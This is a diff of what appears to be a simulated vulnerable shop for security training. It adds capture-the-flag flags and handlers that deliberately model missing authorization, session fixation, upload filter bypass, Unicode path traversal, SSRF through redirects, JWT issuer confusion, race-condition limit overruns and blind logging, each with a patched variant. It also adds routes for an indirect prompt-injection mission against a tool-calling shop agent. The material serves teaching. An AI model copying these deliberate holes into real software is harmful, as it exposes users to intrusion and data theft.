@@ -84,6 +84,13 @@ export interface Assessment {
   protoPollution: boolean;
   protoGadget: boolean;
   cacheDeception: boolean;
+  missingAuth: boolean; missingAuthDalam: boolean; sessionFixation: boolean;
+  uploadBypass: boolean; unicodeNorm: boolean; ssrfRedirect: boolean;
+  jwtIssuer: boolean; jwtExpired: boolean; limitOverrun: boolean;
+  loggingButa: boolean; graphqlBocor: boolean; graphqlBatch: boolean;
+  commandInjection: boolean; deserialisasi: boolean; corsBocor: boolean; clickjacking: boolean;
+  oauthRedirect: boolean; oauthState: boolean; samlDifferential: boolean;
+  cachePoisoning: boolean; aiIndirect: boolean; aiAgency: boolean; supplyChain: boolean;
   flagsTerbuka: string[];
   kebisingan: number;
   kewaspadaan: number; // 0..3
@@ -139,6 +146,28 @@ export const FLAG_MISI: Record<string, string> = {
   ssti: 'FTK{ssti_error_template_bocor}',
   protoGadget: 'FTK{prototype_pollution_gadget_diskon}',
   cacheDeception: 'FTK{cache_deception_halaman_privat}',
+  missingAuth: 'FTK{missing_auth_api_internal_tanpa_sesi}',
+  sessionFixation: 'FTK{session_fixation_sid_pilihan_penyerang}',
+  uploadBypass: 'FTK{upload_bypass_ekstensi_ganda_sniffing}',
+  unicodeNorm: 'FTK{unicode_normalisasi_cek_sebelum_tafsir}',
+  ssrfRedirect: 'FTK{ssrf_redirect_allowlist_dilewati}',
+  jwtIssuer: 'FTK{jwt_issuer_palsu_exp_kedaluwarsa}',
+  jwtExpired: 'FTK{jwt_issuer_palsu_exp_kedaluwarsa}',
+  limitOverrun: 'FTK{limit_overrun_poin_paralel}',
+  loggingButa: 'FTK{logging_buta_serangan_tanpa_jejak}',
+  graphqlBocor: 'FTK{graphql_introspection_batching}',
+  graphqlBatch: 'FTK{graphql_introspection_batching}',
+  commandInjection: 'FTK{command_injection_ping_virtual}',
+  deserialisasi: 'FTK{deserialisasi_gadget_admin}',
+  corsBocor: 'FTK{cors_origin_dipantulkan_credentials}',
+  clickjacking: 'FTK{clickjacking_overlay_transfer}',
+  oauthRedirect: 'FTK{oauth_redirect_prefix_state_csrf}',
+  oauthState: 'FTK{oauth_redirect_prefix_state_csrf}',
+  samlDifferential: 'FTK{saml_parser_differential_wrapping}',
+  cachePoisoning: 'FTK{cache_poisoning_header_tak_terkunci}',
+  aiIndirect: 'FTK{indirect_prompt_injection_excessive_agency}',
+  aiAgency: 'FTK{indirect_prompt_injection_excessive_agency}',
+  supplyChain: 'FTK{supply_chain_integrity_analisis}',
 };
 
 // JWT virtual termodel: tanda tangan hash deterministik (bukan HMAC
@@ -203,7 +232,7 @@ const VFS: Record<string, string> = {
 const esc = (s: string) =>
   s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
 
-export interface WorldConfig { ditambal?: { sqli?: boolean; xss?: boolean; traversal?: boolean; ssrf?: boolean; idor?: boolean; berkas?: boolean; auth?: boolean; reset?: boolean; csrf?: boolean; upload?: boolean; jwt?: boolean; logic?: boolean; header?: boolean; api?: boolean; ai?: boolean; pathEquiv?: boolean; agenKurir?: boolean; secondOrder?: boolean; orm?: boolean; xssBlind?: boolean; mxss?: boolean; mfa?: boolean; csrfLanjutan?: boolean; ssrfBlind?: boolean; jwtConfusion?: boolean; race?: boolean; ssti?: boolean; proto?: boolean; cache?: boolean } }
+export interface WorldConfig { ditambal?: { sqli?: boolean; xss?: boolean; traversal?: boolean; ssrf?: boolean; idor?: boolean; berkas?: boolean; auth?: boolean; reset?: boolean; csrf?: boolean; upload?: boolean; jwt?: boolean; logic?: boolean; header?: boolean; api?: boolean; ai?: boolean; pathEquiv?: boolean; agenKurir?: boolean; secondOrder?: boolean; orm?: boolean; xssBlind?: boolean; mxss?: boolean; mfa?: boolean; csrfLanjutan?: boolean; ssrfBlind?: boolean; jwtConfusion?: boolean; race?: boolean; ssti?: boolean; proto?: boolean; cache?: boolean; missingAuth?: boolean; sessionFixation?: boolean; uploadBypass?: boolean; unicode?: boolean; ssrfRedirect?: boolean; jwtIssuer?: boolean; limit?: boolean; logging?: boolean; graphql?: boolean; command?: boolean; deserialisasi?: boolean; cors?: boolean; clickjacking?: boolean; oauth?: boolean; saml?: boolean; cachePoisoning?: boolean; aiAgency?: boolean; supplyChain?: boolean } }
 export class VirtualWorld {
   private db: DbAdapter;
   private cfg: WorldConfig;
@@ -275,6 +304,13 @@ export class VirtualWorld {
     protoPollution: false,
     protoGadget: false,
     cacheDeception: false,
+    missingAuth: false, missingAuthDalam: false, sessionFixation: false,
+    uploadBypass: false, unicodeNorm: false, ssrfRedirect: false,
+    jwtIssuer: false, jwtExpired: false, limitOverrun: false,
+    loggingButa: false, graphqlBocor: false, graphqlBatch: false,
+    commandInjection: false, deserialisasi: false, corsBocor: false, clickjacking: false,
+    oauthRedirect: false, oauthState: false, samlDifferential: false,
+    cachePoisoning: false, aiIndirect: false, aiAgency: false, supplyChain: false,
     lockoutTerjadi: false,
     sesiDibatalkan: false,
   };
@@ -307,6 +343,18 @@ export class VirtualWorld {
   private preferensi: Record<string, unknown> = { tema: 'terang', bahasa: 'id' };
   private cacheBersama = new Map<string, string>();
   private probeEkstensi = 0;
+  private sesiFix = new Map<string, string | null>();
+  private fotoUploads = new Map<string, { isi: string; tipe: string }>();
+  private probeInternal = 0;
+  private poinSaldo = 50000;
+  private poinTarikTotal = 0;
+  private aksesSensitifTanpaLog = false;
+  private oauthKode = new Map<string, string>();
+  private oauthSeq = 0;
+  private racunCache = new Map<string, string>();
+  private ulasanProduk: string[] = ['Kopinya wangi, pengiriman cepat.'];
+  private temuanRantai = new Set<string>();
+  private logKeamanan: string[] = ['login sari@mail.local berhasil (demo)'];
 
   constructor(db: DbAdapter, cfg: WorldConfig = {}) {
     this.db = db; this.cfg = cfg;
@@ -449,6 +497,41 @@ export class VirtualWorld {
     if (p === '/panel-fitur') return this.panelFitur();
     if (p === '/akun/profil') return this.akunProfil(req, p);
     if (p.startsWith('/akun/profil.')) return this.akunProfil(req, p);
+    if (p.startsWith('/api/internal/')) return this.apiInternal(p, req);
+    if (p === '/masuk-sesi') return this.masukSesi(u, req);
+    if (p === '/profil-sesi') return this.profilSesi(req);
+    if (p === '/unggah-foto' && req.method === 'POST') return this.unggahFoto(req);
+    if (p === '/unggah-foto') return this.respond(200, this.page('Foto produk', '<h1>Unggah foto produk</h1><p>Kirim POST nama, isi, tipe ke /unggah-foto. Filter toko: ekstensi php/html diblokir, Content-Type harus image/*. Foto tersimpan di /foto/&lt;nama&gt;.</p>'));
+    if (p.startsWith('/foto/')) return this.fotoTersimpan(p.slice(6));
+    if (p === '/berkas-unicode') return this.berkasUnicode(u);
+    if (p === '/ambil-pemasok') return this.ambilPemasok(u);
+    if (p === '/keluar') return this.respond(302, this.page('Keluar', '<p>Redirect keluar toko (tautan pemasok).</p>'));
+    if (p === '/token-issuer') return this.tokenIssuer();
+    if (p === '/api/admin-jwt3') return this.adminJwt3(u, req);
+    if (p === '/poin') return this.poinPage(req);
+    if (p === '/poin/tarik' && req.method === 'POST') return this.tarikPoin(req);
+    if (p === '/data/pelanggan-semua') return this.dataSensitif('ekspor pelanggan');
+    if (p === '/promo-internal') return this.dataSensitif('promo internal');
+    if (p === '/log-keamanan') return this.logKeamananPage();
+    if (p === '/graphql') return this.graphql(req);
+    if (p === '/ping') return this.pingVirtual(u);
+    if (p === '/api/sesi-serial') return this.sesiSerial(u, req);
+    if (p === '/api/cors-profil') return this.corsProfil(req);
+    if (p === '/halaman-penyerang-cors') return this.halamanPenyerangCors();
+    if (p === '/pengaturan-transfer') return this.pengaturanTransfer();
+    if (p === '/halaman-penyerang-frame') return this.halamanPenyerangFrame(u);
+    if (p === '/oauth/authorize') return this.oauthAuthorize(u);
+    if (p === '/oauth/token') return this.oauthToken(u);
+    if (p === '/oauth/callback') return this.oauthCallback(u, req);
+    if (p === '/saml/acs' && req.method === 'POST') return this.samlAcs(req);
+    if (p === '/saml/login') return this.respond(200, this.page('SSO SAML', '<h1>Masuk SSO SAML (model)</h1><p>IdP menerbitkan Assertion bertanda tangan untuk sari@mail.local. POST assertion XML ke /saml/acs. Dua parser termodel: pemeriksa tanda tangan dan aplikasi.</p><pre>&lt;Assertion ID="sah"&gt;&lt;NameID&gt;sari@mail.local&lt;/NameID&gt;&lt;Signature&gt;valid&lt;/Signature&gt;&lt;/Assertion&gt;</pre>'));
+    if (p === '/promo-cache') return this.promoCache(u, req);
+    if (p === '/ulasan-produk' && req.method === 'POST') return this.ulasanProdukPost(req);
+    if (p === '/ulasan-produk') return this.respond(200, this.page('Ulasan produk', `<h1>Ulasan Kopi Robusta</h1><ul>${this.ulasanProduk.map((x) => `<li>${esc(x)}</li>`).join('')}</ul><p>POST isi ke /ulasan-produk. Asisten agen membaca ulasan ini saat diminta ringkasan.</p>`));
+    if (p === '/asisten-agen' && req.method === 'POST') return this.asistenAgen(req);
+    if (p === '/asisten-agen') return this.respond(200, this.page('Asisten agen', '<h1>Asisten agen toko (model aturan)</h1><p>Bisa meringkas ulasan dan memanggil alat: refund, ubahHarga, kirimPromo. POST pesan ke /asisten-agen. Bukan LLM sungguhan.</p>'));
+    if (p === '/rantai-pasok') return this.rantaiPasok();
+    if (p === '/rantai-pasok/periksa') return this.rantaiPeriksa(u);
     if (p === '/status-pengiriman') return this.statusPengiriman();
     if (p === '/gudang/agen') return this.agenInfo();
     if (p === '/gudang/agen/daftar' && req.method === 'POST') return this.agenDaftar(req);
@@ -1719,6 +1802,22 @@ Query: SELECT * FROM produk WHERE id='${esc(id)}'</pre></div>`));
       return [this.respond(429, this.page('429', '<div class="err">Batch paralel terlalu besar diblokir anti-fraud toko.</div>'))];
     }
     const email = this.sessions.user(req.cookies?.sesi ?? '', this.clock.t);
+    if (req.url.includes('/poin/tarik') && email) {
+      const jumlah = Number(new URLSearchParams(req.body ?? '').get('jumlah') ?? 0);
+      if (this.cfg.ditambal?.limit) return Array.from({ length: n }, () => this.tarikPoin(req));
+      const lolos = jumlah > 0 && this.poinTarikTotal + jumlah <= 30000 && this.poinSaldo >= jumlah;
+      const hasil: VResponse[] = [];
+      for (let i = 0; i < n; i++) {
+        if (!lolos) { hasil.push(this.respond(409, this.page('409', '<p>Penarikan melewati limit harian Rp30.000.</p>'))); continue; }
+        this.poinSaldo -= jumlah; this.poinTarikTotal += jumlah;
+        hasil.push(this.respond(200, this.page('Poin', `<p>Penarikan paralel ${i + 1}/${n}: Rp${jumlah.toLocaleString('id-ID')}. Total hari ini Rp${this.poinTarikTotal.toLocaleString('id-ID')}.</p>`)));
+      }
+      if (lolos && this.poinTarikTotal > 30000 && !this.state.limitOverrun) {
+        this.state.limitOverrun = true;
+        this.log('limit-overrun', `${n} penarikan paralel melewati limit harian: total Rp${this.poinTarikTotal.toLocaleString('id-ID')}`);
+      }
+      return hasil;
+    }
     const kode = new URLSearchParams(req.body ?? '').get('kode') ?? '';
     if (!req.url.includes('/voucher/tukar') || !email || kode !== 'HEMAT50')
       return Array.from({ length: n }, () => this.handle(req));
@@ -1900,6 +1999,633 @@ Filter aktif: kata config diblokir, dunder disandbox</pre></div>`));
     return r;
   }
 
+  // ---- G3b unit 1 ----
+  // Missing authorization API (CWE-306): endpoint internal tanpa
+  // autentikasi sama sekali; endpoint tetangga berotorisasi benar
+  // adalah jalan buntu pembandingnya.
+  private apiInternal(p: string, req: VRequest): VResponse {
+    const dikenal = ['/api/internal/laporan-penjualan', '/api/internal/pelanggan-ringkas', '/api/internal/ekspor'];
+    if (!dikenal.includes(p)) {
+      this.probeInternal += 1;
+      this.log('probe-api-internal', `${p} tidak ada (${this.probeInternal} probe)`, true);
+      return this.respond(404, this.page('404', '<p>Endpoint internal tidak dikenal.</p>'));
+    }
+    if (this.cfg.ditambal?.missingAuth) {
+      const email = this.sessions.user(req.cookies?.sesi ?? '', this.clock.t);
+      if (email !== 'admin@wirasekara.local') {
+        this.log('api-internal-ditolak-tambal', `${p} tanpa sesi admin ditolak`, true);
+        return this.respond(401, this.page('401', '<p>Endpoint internal mewajibkan sesi admin.</p>'));
+      }
+    }
+    if (p === '/api/internal/ekspor') {
+      const sah = (req.headers?.authorization ?? '') === 'Bearer token-layanan-internal-7419' && this.state.missingAuth;
+      if (!sah) return this.respond(401, this.page('401', '<p>Ekspor butuh token layanan internal.</p>'));
+      if (!this.state.missingAuthDalam) { this.state.missingAuthDalam = true; this.log('missing-auth-dalam', 'token layanan dari laporan tanpa auth membuka ekspor'); }
+      return this.respond(200, this.page('Ekspor internal', '<h1>Ekspor pelanggan internal</h1><pre>sari@mail.local · budi@mail.local · dewi@mail.local · margin per produk</pre>'));
+    }
+    if (!this.state.missingAuth) { this.state.missingAuth = true; this.log('missing-auth', `${p} menjawab tanpa sesi apa pun`); }
+    return p.endsWith('laporan-penjualan')
+      ? this.respond(200, this.page('Laporan internal', '<h1>Laporan penjualan internal</h1><p>Total Rp12.450.000 · margin rahasia 45%.</p><p>Token layanan untuk ekspor: <code>token-layanan-internal-7419</code> (Bearer ke /api/internal/ekspor).</p>'))
+      : this.respond(200, this.page('Pelanggan ringkas', '<h1>Ringkasan pelanggan internal</h1><pre>3 pelanggan aktif · 1 admin · nilai keranjang rata-rata Rp86.000</pre>'));
+  }
+
+  // Session fixation (CWE-384): SID pilihan penyerang diterima
+  // sebelum login dan TIDAK dirotasi sesudah login; cookie tanpa
+  // HttpOnly/SameSite dinyatakan di halaman.
+  private masukSesi(u: URL, req: VRequest): VResponse {
+    if (req.method === 'POST') {
+      const form = new URLSearchParams(req.body ?? '');
+      const email = form.get('email') ?? '', sandi = form.get('sandi') ?? '';
+      const sidMasuk = req.cookies?.sesiFix ?? form.get('sid') ?? '';
+      const sah = (email === 'sari@mail.local' && sandi === 'kopi123') || (email === 'budi@mail.local' && sandi === 'budi2026');
+      if (!sah) { this.log('fixation-login-gagal', email, true); return this.respond(401, this.page('Gagal', '<p>Email atau kata sandi salah.</p>')); }
+      if (this.cfg.ditambal?.sessionFixation) {
+        const baru = this.sessions.create(email, this.clock.t);
+        if (sidMasuk) this.sesiFix.delete(sidMasuk);
+        this.log('fixation-ditambal-rotasi', 'SID dirotasi sesudah login; SID lama mati');
+        return this.respond(200, this.page('Profil', `<h1>Halo, ${esc(email)}</h1><p>SID dirotasi sesudah login. Cookie baru: HttpOnly; SameSite=Lax; Path=/.</p>`), { sesiFix: baru });
+      }
+      const sid = sidMasuk || 'sid-anonim-' + (this.sesiFix.size + 1);
+      const dipilihPenyerang = /^tetap-/.test(sid);
+      this.sesiFix.set(sid, email);
+      this.log('fixation-login', `${email} masuk dengan SID ${sid}${dipilihPenyerang ? ' (pilihan penyerang, tidak dirotasi)' : ''}`);
+      return this.respond(200, this.page('Profil', `<h1>Halo, ${esc(email)}</h1><p>Cookie sesiFix=${esc(sid)}; Path=/ (tanpa HttpOnly, tanpa SameSite — flag lemah).</p>`), { sesiFix: sid });
+    }
+    const sid = u.searchParams.get('sid') ?? '';
+    if (sid) {
+      if (!this.sesiFix.has(sid)) this.sesiFix.set(sid, null);
+      this.log('fixation-sid-ditanam', `SID ${sid} diterima sebelum login`);
+      return this.respond(200, this.page('Masuk', `<h1>Masuk</h1><p>SID <code>${esc(sid)}</code> diterima toko. Korban yang masuk lewat tautan ini memakai SID yang sama. POST email & sandi ke /masuk-sesi.</p>`), { sesiFix: sid });
+    }
+    return this.respond(200, this.page('Masuk', '<h1>Masuk</h1><p>POST email & sandi ke /masuk-sesi. Tautan masuk bisa membawa ?sid=…</p>'));
+  }
+  private profilSesi(req: VRequest): VResponse {
+    const sid = req.cookies?.sesiFix ?? '';
+    const email = this.cfg.ditambal?.sessionFixation
+      ? this.sessions.user(sid, this.clock.t)
+      : (this.sesiFix.get(sid) ?? null);
+    if (!email) return this.respond(401, this.page('401', '<p>SID tidak dikenal atau belum masuk.</p>'));
+    if (/^tetap-/.test(sid) && !this.cfg.ditambal?.sessionFixation && !this.state.sessionFixation) {
+      this.state.sessionFixation = true;
+      this.log('session-fixation', `profil ${email} dibuka dengan SID pilihan penyerang ${sid}`);
+    }
+    return this.respond(200, this.page('Profil', `<h1>Profil ${esc(email)}</h1><p>Alamat tersimpan + riwayat pesanan akun ini.</p>`));
+  }
+
+  // Bypass ekstensi & content-type upload (CWE-434): daftar hitam
+  // ekstensi akhir + Content-Type dipercaya; server menafsir segmen
+  // .php. di tengah nama (kelas Apache multi-view) dan men-sniff isi.
+  private unggahFoto(req: VRequest): VResponse {
+    const form = new URLSearchParams(req.body ?? '');
+    const nama = (form.get('nama') ?? 'foto.jpg').replace(/[^\w.\-]/g, '');
+    const isi = form.get('isi') ?? '';
+    const tipe = (form.get('tipe') ?? '').toLowerCase();
+    const extAkhir = nama.split('.').pop()?.toLowerCase() ?? '';
+    if (this.cfg.ditambal?.uploadBypass) {
+      const magicGambar = /^\xFF\xD8|^\x89PNG|^GIF8/.test(isi) || isi.startsWith('JPEG') || isi.startsWith('PNG');
+      if (!['jpg', 'jpeg', 'png', 'gif'].includes(extAkhir) || nama.split('.').length > 2 || !magicGambar) {
+        this.log('upload-bypass-ditolak-tambal', `${nama} ditolak allowlist+magic`, true);
+        return this.respond(400, this.page('Ditolak', '<p>Allowlist ekstensi tunggal + magic bytes gambar wajib; nama diganti server.</p>'));
+      }
+      this.fotoUploads.set('foto-acak.jpg', { isi, tipe: 'image/jpeg' });
+      return this.respond(201, this.page('Foto', '<p>Foto tersimpan sebagai /foto/foto-acak.jpg, disajikan image/jpeg + nosniff.</p>'));
+    }
+    if (['php', 'html', 'htm', 'exe'].includes(extAkhir)) {
+      this.log('upload-bypass-filter', `${nama} ekstensi akhir diblokir daftar hitam`, true);
+      return this.respond(403, this.page('Filter', `<p>Ekstensi .${esc(extAkhir)} diblokir daftar hitam toko.</p>`));
+    }
+    if (!tipe.startsWith('image/')) {
+      this.log('upload-bypass-tipe', `${nama} tipe ${tipe} bukan gambar`, true);
+      return this.respond(400, this.page('Ditolak', '<p>Content-Type harus image/*.</p>'));
+    }
+    this.fotoUploads.set(nama, { isi, tipe });
+    this.log('upload-bypass-tersimpan', `${nama} (${tipe}) tersimpan`, /php|script/i.test(isi));
+    return this.respond(201, this.page('Foto', `<p>Foto tersimpan di /foto/${esc(nama)} — buka untuk melihatnya.</p>`));
+  }
+  private fotoTersimpan(namaMentah: string): VResponse {
+    const nama = decodeURIComponent(namaMentah);
+    const f = this.fotoUploads.get(nama);
+    if (!f) return this.respond(404, this.page('404', '<p>Foto tidak ditemukan.</p>'));
+    const segmenPhp = /\.php\./i.test(nama) || /\.phtml$/i.test(nama);
+    const sniffAktif = /<\?php|<script/i.test(f.isi) && !/^\xFF\xD8|^\x89PNG|^GIF8/.test(f.isi);
+    if (!this.cfg.ditambal?.uploadBypass && (segmenPhp || sniffAktif) && /<\?php|<script/i.test(f.isi)) {
+      if (!this.state.uploadBypass) { this.state.uploadBypass = true; this.log('upload-bypass', `${nama} dieksekusi (${segmenPhp ? 'segmen .php. di tengah nama' : 'sniffing isi mengalahkan Content-Type'})`); }
+      return this.respond(200, this.page('Kode aktif', '<p>Kode aktifmu berjalan di server toko (virtual): uid=toko-app, direktori /var/www/toko.</p>'));
+    }
+    return this.respond(200, this.page('Foto', `<pre>${esc(f.isi)}</pre><p>(disajikan sebagai ${esc(f.tipe)}, tidak dieksekusi)</p>`));
+  }
+
+  // Normalisasi Unicode/path (CWE-73/22): cek keamanan berjalan
+  // SEBELUM normalisasi NFKC; handler menormalisasi sesudahnya.
+  private berkasUnicode(u: URL): VResponse {
+    const nama = u.searchParams.get('nama') ?? 'robots.txt';
+    const ternormalisasi = nama.normalize('NFKC');
+    const cek = this.cfg.ditambal?.unicode ? ternormalisasi : nama;
+    if (cek.includes('../') || cek === '.env' || cek.includes('/.env')) {
+      this.log('unicode-diblokir', `${nama} kena cek ${this.cfg.ditambal?.unicode ? 'sesudah' : 'sebelum'} normalisasi`, true);
+      return this.respond(403, this.page('Terlarang', '<p>Path keluar webroot / berkas .env diblokir cek toko.</p>'));
+    }
+    if (/%25[0-9a-f]{2}/i.test(nama)) {
+      this.log('unicode-encoding-ganda', nama, true);
+      return this.respond(404, this.page('404', '<p>Encoding ganda tidak diselesaikan handler.</p>'));
+    }
+    const hasil = this.vfs.readWebroot('/var/www/toko', ternormalisasi, true);
+    if (!hasil) return this.respond(404, this.page('404', `<p>Berkas ${esc(ternormalisasi)} tidak ada.</p>`));
+    if (hasil.keluar && nama !== ternormalisasi && !this.state.unicodeNorm) {
+      this.state.unicodeNorm = true;
+      this.log('unicode-normalisasi', `${nama} lolos cek, ternormalisasi ${ternormalisasi} keluar webroot`);
+    }
+    return this.respond(200, this.page('Berkas', `<pre>${esc(hasil.isi)}</pre><p>Path ter-resolusi: <code>${esc(hasil.path)}</code></p>`));
+  }
+
+  // SSRF bypass allowlist redirect (CWE-918): allowlist hanya
+  // memeriksa URL awal; redirect pemasok diikuti tanpa validasi ulang.
+  private ambilPemasok(u: URL): VResponse {
+    const target = u.searchParams.get('url') ?? '';
+    let t: URL;
+    try { t = new URL(target); } catch { return this.respond(400, this.page('400', '<p>URL tidak sah.</p>')); }
+    if (t.hostname !== 'pemasok.local') {
+      this.log('ssrf-redirect-allowlist', `${t.hostname} di luar allowlist pemasok`, true);
+      return this.respond(403, this.page('Ditolak', '<p>Allowlist: hanya pemasok.local yang boleh diambil server toko.</p>'));
+    }
+    if (t.pathname === '/katalog') return this.respond(200, this.page('Katalog pemasok', '<p>Katalog pemasok: kopi, beras, gula (harga grosir).</p>'));
+    if (t.pathname === '/redirect' || t.pathname === '/keluar') {
+      const ke = t.searchParams.get('ke') ?? '';
+      let tujuan: URL;
+      try { tujuan = new URL(ke); } catch { return this.respond(400, this.page('400', '<p>Tujuan redirect tidak sah.</p>')); }
+      if (this.cfg.ditambal?.ssrfRedirect && tujuan.hostname !== 'pemasok.local') {
+        this.log('ssrf-redirect-ditolak-tambal', `redirect ke ${tujuan.hostname} divalidasi ulang dan ditolak`, true);
+        return this.respond(403, this.page('Ditolak', '<p>Setiap lompatan redirect divalidasi ulang terhadap allowlist.</p>'));
+      }
+      if (tujuan.hostname === 'pemasok.local' && tujuan.pathname === '/redirect') {
+        this.log('ssrf-redirect-loop', 'redirect berputar dihentikan batas lompatan', true);
+        return this.respond(508, this.page('508', '<p>Terlalu banyak lompatan redirect.</p>'));
+      }
+      const isi = this.internal.fetchFromApp(ke);
+      if (isi !== null) {
+        if (!this.state.ssrfRedirect) { this.state.ssrfRedirect = true; this.log('ssrf-redirect', `allowlist pemasok dilewati redirect ke ${tujuan.hostname}`); }
+        return this.respond(200, this.page('Hasil ambil pemasok', `<p>Redirect pemasok diikuti server toko ke <code>${esc(ke)}</code>:</p><pre>${esc(isi)}</pre>`));
+      }
+      return this.respond(502, this.page('Galat', `<p>Tidak bisa mengambil ${esc(ke)}.</p>`));
+    }
+    return this.respond(404, this.page('404', '<p>Halaman pemasok tidak ada. Coba /katalog.</p>'));
+  }
+
+
+  // ---- G3b unit 2 ----
+  // JWT issuer/cache confusion + expired tak dicek (CWE-347/613):
+  // verifier mengambil kunci dari iss token (dimodelkan nama kunci
+  // per host issuer) dan tidak memeriksa exp. Tanda tangan hash
+  // termodel seperti misi JWT lain, dinyatakan terbuka.
+  private tokenIssuer(): VResponse {
+    const sah = jwtBuat({ sub: 'sari@mail.local', peran: 'pelanggan', iss: 'https://wirasekara.local', exp: 1893456000 }, 'kunci-issuer-wirasekara.local');
+    const lama = jwtBuat({ sub: 'admin@wirasekara.local', peran: 'admin', iss: 'https://wirasekara.local', exp: 1577836800 }, 'kunci-issuer-wirasekara.local');
+    return this.respond(200, this.page('Token issuer',
+      `<h1>Token API-mu (Sari)</h1><pre>${sah}</pre><p>Verifier mengambil kunci verifikasi dari URL <code>iss</code> token (model virtual: kunci bernama <code>kunci-issuer-&lt;host&gt;</code>). Endpoint admin: GET /api/admin-jwt3 Bearer.</p><p>Token admin lama yang bocor di repositori publik (exp 2020):</p><pre>${lama}</pre>`));
+  }
+  private adminJwt3(u: URL, req: VRequest): VResponse {
+    const mentah = (req.headers?.authorization ?? '').replace(/^Bearer\s+/i, '') || u.searchParams.get('token') || '';
+    const [head, body, sig] = mentah.split('.');
+    let header: any = {}, payload: any = {};
+    try {
+      const dec = (x: string) => JSON.parse(atob(x.replace(/-/g, '+').replace(/_/g, '/')));
+      header = dec(head); payload = dec(body);
+    } catch { return this.respond(401, this.page('401', '<p>Token tidak terbaca.</p>')); }
+    const iss = String(payload.iss ?? '');
+    let hostIss = '';
+    try { hostIss = new URL(iss).hostname; } catch { /* iss bukan URL */ }
+    if (this.cfg.ditambal?.jwtIssuer) {
+      const expSah = typeof payload.exp === 'number' && payload.exp > 1767225600; // > 2026-01-01 virtual
+      if (iss !== 'https://wirasekara.local' || !expSah || sig !== jwtTandaTangan(`${head}.${body}`, 'kunci-issuer-wirasekara.local')) {
+        this.log('jwt3-ditolak-tambal', `iss=${iss} exp=${payload.exp} ditolak allowlist/exp`, true);
+        return this.respond(401, this.page('401', '<p>Issuer tidak di allowlist atau token kedaluwarsa.</p>'));
+      }
+    } else {
+      // Rentan: kunci dipilih dari iss yang dikendalikan penyerang,
+      // exp tidak pernah diperiksa.
+      if (!hostIss || sig !== jwtTandaTangan(`${head}.${body}`, 'kunci-issuer-' + hostIss)) {
+        this.log('jwt3-ditolak', `iss=${iss} tanda tangan tidak cocok kunci issuer-nya`, true);
+        return this.respond(401, this.page('401', '<p>Tanda tangan tidak cocok dengan kunci issuer token.</p>'));
+      }
+    }
+    if (payload.peran !== 'admin') return this.respond(403, this.page('403', '<p>Peran pelanggan tidak cukup.</p>'));
+    if (!this.cfg.ditambal?.jwtIssuer) {
+      if (hostIss !== 'wirasekara.local' && !this.state.jwtIssuer) {
+        this.state.jwtIssuer = true; this.log('jwt-issuer-palsu', `token admin dari issuer penyerang ${iss} diterima`);
+      }
+      if (typeof payload.exp === 'number' && payload.exp < 1767225600 && !this.state.jwtExpired) {
+        this.state.jwtExpired = true; this.log('jwt-expired', 'token admin kedaluwarsa 2020 tetap diterima');
+      }
+    }
+    return this.respond(200, this.page('Admin JWT issuer', '<h1>Panel admin (JWT issuer)</h1><p>Total penjualan Rp12.450.000.</p>'));
+  }
+
+  // Limit overrun saldo/poin (CWE-362/770): limit harian dicek per
+  // request tanpa atomik; paralel melewatinya (handleParallel).
+  private poinPage(req: VRequest): VResponse {
+    const email = this.sessions.user(req.cookies?.sesi ?? '', this.clock.t);
+    if (!email) return this.respond(401, this.page('401', '<p>Masuk dulu sebagai Sari (demo).</p>'));
+    return this.respond(200, this.page('Poin toko',
+      `<h1>Poin ${esc(email)}</h1><p>Saldo poin Rp${this.poinSaldo.toLocaleString('id-ID')} · sudah ditarik hari ini Rp${this.poinTarikTotal.toLocaleString('id-ID')} · limit harian Rp30.000.</p><p>POST /poin/tarik (jumlah). Repeater/terminal bisa mengirim paralel.</p>`));
+  }
+  private tarikPoin(req: VRequest): VResponse {
+    const email = this.sessions.user(req.cookies?.sesi ?? '', this.clock.t);
+    if (!email) return this.respond(401, this.page('401', '<p>Sesi tidak berlaku.</p>'));
+    const jumlah = Number(new URLSearchParams(req.body ?? '').get('jumlah') ?? 0);
+    if (!Number.isFinite(jumlah) || jumlah <= 0) {
+      this.log('poin-jumlah-tidak-sah', String(jumlah), true);
+      return this.respond(400, this.page('400', '<p>Jumlah harus positif.</p>'));
+    }
+    if (this.poinTarikTotal + jumlah > 30000 || this.poinSaldo < jumlah) {
+      this.log('poin-limit-ditolak', `tarik Rp${jumlah} melewati limit/saldo`, true);
+      return this.respond(409, this.page('409', '<p>Penarikan melewati limit harian Rp30.000 atau saldo.</p>'));
+    }
+    this.poinSaldo -= jumlah; this.poinTarikTotal += jumlah;
+    return this.respond(200, this.page('Poin', `<p>Penarikan Rp${jumlah.toLocaleString('id-ID')} berhasil. Total hari ini Rp${this.poinTarikTotal.toLocaleString('id-ID')}, saldo Rp${this.poinSaldo.toLocaleString('id-ID')}.</p>`));
+  }
+
+  // Logging/alerting buta (A09:2025, CWE-778): akses data sensitif
+  // berhasil tanpa jejak di log keamanan; perbaikan = catat + alert
+  // + blokir anomali.
+  private dataSensitif(jenis: string): VResponse {
+    if (this.cfg.ditambal?.logging) {
+      this.logKeamanan.push(`ALERT akses ${jenis} tanpa otorisasi diblokir + dicatat`);
+      this.log('logging-ditambal-blokir', `${jenis} diblokir dan tercatat di log keamanan`, true);
+      return this.respond(403, this.page('403', '<p>Akses data sensitif ditolak, dicatat, dan memicu alert keamanan.</p>'));
+    }
+    this.aksesSensitifTanpaLog = true;
+    this.log('akses-sensitif-tanpa-log', `${jenis} terbaca tanpa entri log keamanan`);
+    return this.respond(200, this.page('Data sensitif',
+      jenis === 'ekspor pelanggan'
+        ? '<h1>Ekspor pelanggan</h1><pre>sari@mail.local · budi@mail.local · dewi@mail.local · alamat + riwayat belanja</pre>'
+        : '<h1>Promo internal staf</h1><p>Kode promo staf WIRASEKARA-RAHASIA-50, margin per produk, jadwal gudang.</p>'));
+  }
+  private logKeamananPage(): VResponse {
+    if (this.aksesSensitifTanpaLog && !this.cfg.ditambal?.logging && !this.state.loggingButa) {
+      this.state.loggingButa = true;
+      this.log('logging-buta', 'serangan berhasil dan log keamanan tidak mencatat apa pun');
+    }
+    const items = this.logKeamanan.map((l) => `<li>${esc(l)}</li>`).join('');
+    return this.respond(200, this.page('Log keamanan',
+      `<h1>Log keamanan toko</h1><ul>${items}</ul><p>${this.cfg.ditambal?.logging ? 'Akses sensitif tercatat + alert.' : 'Hanya login yang tercatat. Akses data sensitif, tebakan, dan ekspor tidak meninggalkan jejak.'}</p>`));
+  }
+
+  // GraphQL introspection & batching + rate limit/resource
